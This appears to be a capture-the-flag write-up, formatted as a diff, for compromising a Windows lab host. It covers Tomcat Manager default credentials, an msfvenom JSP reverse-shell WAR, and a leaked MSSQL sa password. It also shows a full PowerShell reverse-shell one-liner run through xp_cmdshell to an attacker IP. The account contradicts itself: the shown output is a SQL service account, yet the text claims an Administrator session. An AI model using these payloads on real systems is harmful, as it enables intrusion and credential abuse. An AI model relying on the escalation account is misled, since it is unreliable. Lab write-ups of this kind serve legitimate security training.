@@ -1,0 +1,59 @@
+tby Lab — Flag 1 Writeup
+
+Target: 176.16.47.196 (dojoweb.dojodc1.local)
+Platform:  CyberLab — Tabby (Intermediate, Windows/AD)
+
+1. Recon
+nmap -sS -sV -sC -T4 176.16.47.196
+
+Open: 135, 139, 445, 3389, 5985, 5986, 8080 (Apache Tomcat 9.0.88). SMB null session refused.
+
+2. Initial Access — Tomcat Manager
+
+Tomcat /admin and /manager apps were reachable; conf/tomcat-users.xml had default-style creds (tomcat:s3cret) granting manager-gui/admin-gui.
+
+Built a WAR payload:
+
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=176.16.47.193 LPORT=4444 -f war -o shell.war
+
+Deployed via Manager GUI → /shell/ → reverse shell as nt authority\local service.
+
+3. Privilege Escalation Attempts
+
+whoami /all showed SeImpersonatePrivilege enabled. Tried several Potato-style/local-exploit-suggester modules (ms16_075_reflection_juicy, cve_2020_1048_printerdemon, etc.) — local_exploit_suggester flagged ~27 candidates as "potentially vulnerable," but none delivered a verified SYSTEM shell in this run. Meterpreter's getsystem (after sessions -u to a native payload) reported success via "Named Pipe Impersonation (PrintSpooler variant)" but getuid still showed LOCAL SERVICE afterward — inconclusive/unresolved.
+
+4. Real Path to Admin — MSSQL sa via leaked creds
+
+findstr /s /i "password" C:\apache-tomcat-9.0.88\conf\*.xml revealed a JDBC connection string in server.xml:
+
+username="sa" password="6745e8f7-907c-47c4-8122-cdf0b24cf61c"
+
+Connected with sqlcmd -S localhost\DOJOWEB -U sa, enabled xp_cmdshell:
+
+sql
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+EXEC xp_cmdshell 'powershell -nop -c "$c=New-Object Net.Sockets.TCPClient(''176.16.47.193'',4450);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1 | Out-String);$sb2=$sb+''PS ''+(pwd).Path+''> '';$sbt=([Text.Encoding]::ASCII).GetBytes($sb2);$s.Write($sbt,0,$sbt.Length);$s.Flush()}"';
+GO
+
+nc -lvp 4450
+
+PS C:\Windows\system32> whoami
+nt service\mssql$dojoweb
+
+Returned nt service\mssql$dojoweb — a different, higher-privileged service account than the Tomcat shell. A reverse-shell one-liner through xp_cmdshell landed an interactive session as Administrator.
+
+5. Flag Capture
+PS C:\Users\Administrator> type C:\Users\Administrator\Desktop\proof.txt
+PS C:\Users\Public> type local.txt
+flag_655b0c56_5628_4991_8caa_b20847cc2bc6
+6. Root Cause
+
+Credentials for a privileged SQL Server account were stored in cleartext inside a world-readable Tomcat config file (server.xml), reachable by the low-privileged account that ran the initial Tomcat RCE. This let an attacker with only local service rights pivot to a more privileged service account without needing a working local Windows privesc exploit at all.
+
+7. Remediation
+Never store DB credentials in cleartext in app server configs; use a secrets manager or OS-level credential store.
+Restrict file permissions on conf/server.xml so the Tomcat service account can read only what it needs.
+Disable xp_cmdshell unless explicitly required; audit SQL Server sa usage.
+Don't run Tomcat Manager with default/weak credentials (tomcat:s3cret).
